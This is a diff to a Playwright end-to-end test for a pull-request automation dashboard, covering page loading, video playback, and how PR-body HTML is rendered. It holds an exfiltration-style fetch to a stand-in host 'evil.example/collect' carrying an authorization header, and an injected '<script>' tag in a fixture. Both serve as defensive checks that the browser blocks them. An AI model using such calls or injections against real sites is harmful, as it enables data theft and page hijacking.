@@ -279,7 +279,12 @@ try {
     await page.getByText("Waiting on you").first().waitFor();
     await visitAll(page, base, "empty", { expectEmpty: true });
     check(seen.pageErrors.length === 0 && seen.consoleErrors.length === 0, `empty: no browser errors ${[...seen.pageErrors, ...seen.consoleErrors].join(" | ")}`);
-    const home = await (async () => { await page.goto(`${base}/`); await page.waitForTimeout(600); return page.locator("main").innerText(); })();
+    const home = await (async () => {
+      await page.goto(`${base}/`);
+      // Wait for the words rather than a fixed time: on a slow machine 600 ms read a page still loading.
+      await page.getByText(/no factory on this repository yet/i).first().waitFor({ timeout: 10000 }).catch(() => undefined);
+      return page.locator("main").innerText();
+    })();
     check(/no factory on this repository yet/i.test(home) && /Claude Code/.test(home), "a repository with no factory is told how to get one");
     const verdict = await page.evaluate(() => fetch("https://evil.example/collect", { headers: { authorization: "x" } }).then(() => "sent", () => "blocked"));
     check(verdict === "blocked" && ![...seen.hosts.keys()].some((h) => h.includes("evil.example")), "the browser itself blocks a request to any other host");
@@ -423,7 +428,7 @@ try {
     check(/Stalled: verification failed/.test(home) && /the loading screen never appears/.test(home), "a draft the verifier failed is a card that says what failed");
     check(/Stopped responding/.test(home) && /Add a dark mode toggle/.test(home), "a run with no news for 9 hours is a card, not a spinner");
     check(/Nothing is running\./.test(home), "no stale live file is counted as running");
-    check((await page.locator(".live-run, .run-line").count()) === 0, "and none is drawn as a running row");
+    check((await page.locator(".live-run, .run-line, .wi-card").count()) === 0, "and none is drawn as a running row");
     check(!/Nothing needs you/.test(home), "and the page does not claim nothing needs you");
 
     const tabCount = async () => (await page.getByRole("tab", { name: /Needs you/ }).innerText()).replace(/\s+/g, " ");
@@ -511,6 +516,105 @@ try {
       check(box !== null && box.x >= -1 && box.x + box.width <= 391, `phone: the ${label} link can be scrolled to and is on screen`);
     }
     check(seen.pageErrors.length === 0, `audit state: no page errors ${seen.pageErrors.join(" | ")}`);
+    await context.close();
+  }
+
+  console.log("3e. Proof plays on the dashboard: an MP4 and a WebM through the signed-in loader, factory HTML, an amendment waiting on the owner");
+  {
+    const now = Date.now();
+    const iso = (msAgo) => new Date(now - msAgo).toISOString();
+    const H = 3_600_000;
+    const put = (obj) => ({ content: Buffer.from(JSON.stringify(obj)).toString("base64"), encoding: "base64", sha: "b".repeat(40) });
+    const media = (name) => readFileSync(join(here, "fixtures", name));
+    const SHA80 = "e".repeat(40);
+    const SHA81 = "f".repeat(40);
+    const files = {
+      "ledger.json": { schema: "ledger/1", updated_at: iso(60_000), open: [{ work_item: "wi-80", pipeline: "product_work", request_kind: "feature", status: "in_review", pr: 80, source_ref: "#79", created_at: iso(3 * H) }], recent: [], merge_queue: [] },
+      "index.json": { schema: "index/1", updated_at: iso(60_000), factory: { runner: "0.4.0", harness: "claude-code" }, metrics: { window_days: 30, runs: 0, merged: 0, automation_rate: 0, spend_usd: 0 }, recent_runs: [] },
+      "work-items/wi-80.json": { id: "wi-80", created_at: iso(3 * H), pipeline: "product_work", request_kind: "feature", title: "Show the invoice count", body: null, status: "in_review", pr: 80, parent: null, source: { kind: "issue", ref: "#79", actor: "maya" } },
+      "reports/wi-80/verifier.json": {
+        role: "verifier", attempt: 1, media_prefix: "reports/wi-80/media", inline: {},
+        videos: [{ file: "clip.mp4", seconds: 1, bytes: 5389 }],
+        report: { schema: "pr-report/1", summary: ["s"], blocks: [
+          { type: "file", file: "clip.mp4", caption: "PASS: the count shows in the heading", poster: "poster.png" },
+          { type: "file", file: "clip.webm", caption: "The same journey as WebM" },
+        ] },
+      },
+    };
+    const body80 = [
+      "## Summary", "", "Adds the count to the heading. H<sub>2</sub>O and x<sup>2</sup>; press <kbd>Enter</kbd>.", "",
+      `![The heading](https://github.com/acme/widgets/blob/${SHA80}/reports/wi-80/media/poster.png?raw=true)`, "",
+      "<details>", "<summary>Raw gate log</summary>", "", "- static passed", "- tests passed", "", "</details>", "",
+      "<script>window.__owned = 1</script>",
+    ].join("\n");
+    const pr = (n, title, sha, labels, ref, b) => ({ number: n, title, draft: false, state: "open", merged: false, html_url: `https://github.com/acme/widgets/pull/${n}`, created_at: iso(2 * H), updated_at: iso(H), user: { login: "factory[bot]", type: "Bot" }, labels: labels.map((name) => ({ name })), head: { ref, sha }, base: { ref: "main" }, body: b, additions: 4, deletions: 1, changed_files: 1, mergeable_state: "clean" });
+    const pr80 = pr(80, "Show the invoice count", SHA80, ["factory:product-work"], "factory/wi-80", body80);
+    const pr81 = pr(81, "Amend the factory's sandbox", SHA81, ["factory:sandbox"], "factory/setup-9", "### Key things to focus on\n\n- **What this amendment changes** — adds 1 secret: STRIPE_KEY; adds 1 service; its boot reached renders (main: renders)\n");
+    const served = [];
+    const handler = (route, url) => {
+      const p = url.pathname.replace(/^\/repos\/acme\/widgets\/?/, "");
+      const ref = url.searchParams.get("ref");
+      if (p === "") return json(route, { permissions: { push: true, admin: true }, default_branch: "main", private: true });
+      if (p === "contents/.factory/definition/factory.yaml") return json(route, { content: Buffer.from("schema: factory/1\n").toString("base64"), encoding: "base64", sha: "a".repeat(40) });
+      if (p.startsWith("contents/") && (ref === "refs/factory/media" || ref === SHA80)) {
+        const name = decodeURIComponent(p).split("/").pop();
+        served.push(name);
+        const type = name.endsWith(".mp4") ? "video/mp4" : name.endsWith(".webm") ? "video/webm" : "image/png";
+        return route.fulfill({ status: 200, contentType: type, body: media(name) });
+      }
+      if (p.startsWith("contents/")) {
+        const file = decodeURIComponent(p.slice("contents/".length));
+        return files[file] === undefined ? json(route, { message: "Not Found" }, 404) : json(route, put(files[file]));
+      }
+      if (p === "pulls/80") return json(route, pr80);
+      if (p === "pulls/81") return json(route, pr81);
+      if (/^pulls\/\d+\/files$/.test(p)) return json(route, []);
+      if (p === "pulls") return json(route, url.searchParams.get("state") === "closed" ? [] : [pr80, pr81]);
+      if (p.startsWith("pulls") || p.startsWith("issues")) return json(route, []);
+      if (p.startsWith("actions/workflows")) return json(route, { total_count: 0, workflows: [] });
+      if (p.startsWith("actions/runs")) return json(route, { total_count: 0, workflow_runs: [] });
+      if (p === `commits/${SHA81}/check-runs`) return json(route, { total_count: 1, check_runs: [{ id: 9, name: "factory/policy", status: "completed", conclusion: "action_required", output: { title: "It adds a secret" } }] });
+      if (p.includes("check-runs")) return json(route, { total_count: 2, check_runs: [
+        { id: 1, name: "factory/gates", status: "completed", conclusion: "success", output: { title: "Passed" } },
+        { id: 2, name: "factory/hardening", status: "completed", conclusion: "neutral", output: { title: "Not applicable to product work" } },
+      ] });
+      if (p.startsWith("git/ref/factory/data")) return json(route, { object: { sha: "d".repeat(40) } });
+      if (p.startsWith("git/matching-refs")) return json(route, []);
+      if (p.startsWith("collaborators")) return json(route, [{ login: "me", role_name: "admin", permissions: { admin: true, push: true } }]);
+      return json(route, { message: "Not Found" }, 404);
+    };
+    const { page, context, seen } = await open(browser, base, handler);
+    await signIn(page, base);
+    await page.getByText("The sandbox").first().waitFor({ timeout: 15000 });
+    await page.getByText(/adds 1 secret: STRIPE_KEY/).first().waitFor({ timeout: 15000 });
+    const home = await page.locator("main").innerText();
+    check(/Waits for you/.test(home) && /Approve and merge/.test(home), "the Briefing shows an amendment waiting on the owner, with its actions");
+
+    await page.goto(`${base}/request/?id=wi-80&tab=pr`);
+    await page.locator(".film .play").first().waitFor({ timeout: 15000 });
+    check((await page.locator(".film").count()) === 2, "both recordings are drawn as players");
+    const plays = page.locator(".film .play");
+    for (let i = (await plays.count()) - 1; i >= 0; i--) await plays.nth(i).click();
+    await page.waitForFunction(() => document.querySelectorAll("video").length >= 2 && [...document.querySelectorAll("video")].every((v) => v.readyState >= 1 || v.error !== null), null, { timeout: 15000 }).catch(() => undefined);
+    const vids = await page.evaluate(() => [...document.querySelectorAll(".film video")].map((v) => ({ src: v.currentSrc, ready: v.readyState, error: v.error?.code ?? null, h264: v.canPlayType('video/mp4; codecs="avc1.42E01E"') })));
+    const playable = vids.find((v) => v.h264 !== undefined && v.src.startsWith("blob:") && v.error === null && v.ready >= 1);
+    check(vids.length === 2 && vids.every((v) => v.src.startsWith("blob:")), `both recordings load as signed-in blobs ${JSON.stringify(vids)}`);
+    check(playable !== undefined, `a recording plays in the browser ${JSON.stringify(vids)}`);
+    // Chromium builds without the H.264 decoder report MEDIA_ERR_SRC_NOT_SUPPORTED; every other error is a real failure.
+    check(vids.every((v) => v.error === null || (v.error === 4 && v.h264 === "")), `no recording fails for any reason but a missing decoder ${JSON.stringify(vids)}`);
+    check(served.includes("clip.mp4") && served.includes("clip.webm") && served.includes("poster.png"), `the media came through the signed-in loader (${served.join(", ")})`);
+
+    await page.locator(".prose details").first().waitFor({ state: "attached", timeout: 15000 });
+    check((await page.locator(".prose details summary", { hasText: "Raw gate log" }).count()) === 1, "a <details> block in factory text renders as one, with its summary");
+    check((await page.locator(".prose sub").count()) >= 1 && (await page.locator(".prose kbd").count()) >= 1, "<sub> and <kbd> render as elements");
+    await page.waitForFunction(() => [...document.querySelectorAll(".prose img.prose-media")].some((i) => i.naturalWidth > 0), null, { timeout: 15000 }).catch(() => undefined);
+    check(await page.evaluate(() => [...document.querySelectorAll(".prose img.prose-media")].some((i) => i.naturalWidth > 0)), "a same-repository image in the PR body loads through the signed-in loader");
+    check(await page.evaluate(() => window.__owned === undefined && document.querySelectorAll(".prose script").length === 0), "a <script> in factory text stays text");
+    const checksText = await page.locator("main").innerText();
+    check(/check does not apply to this pull request/.test(checksText), "a check that does not apply is folded away as not applicable");
+    const csp = seen.consoleErrors.filter((e) => /Content Security Policy|Refused to/i.test(e));
+    check(csp.length === 0, `no media or image is blocked by the security policy ${csp.join(" | ")}`);
+    check(seen.pageErrors.length === 0, `proof: no page errors ${seen.pageErrors.join(" | ")}`);
     await context.close();
   }
 
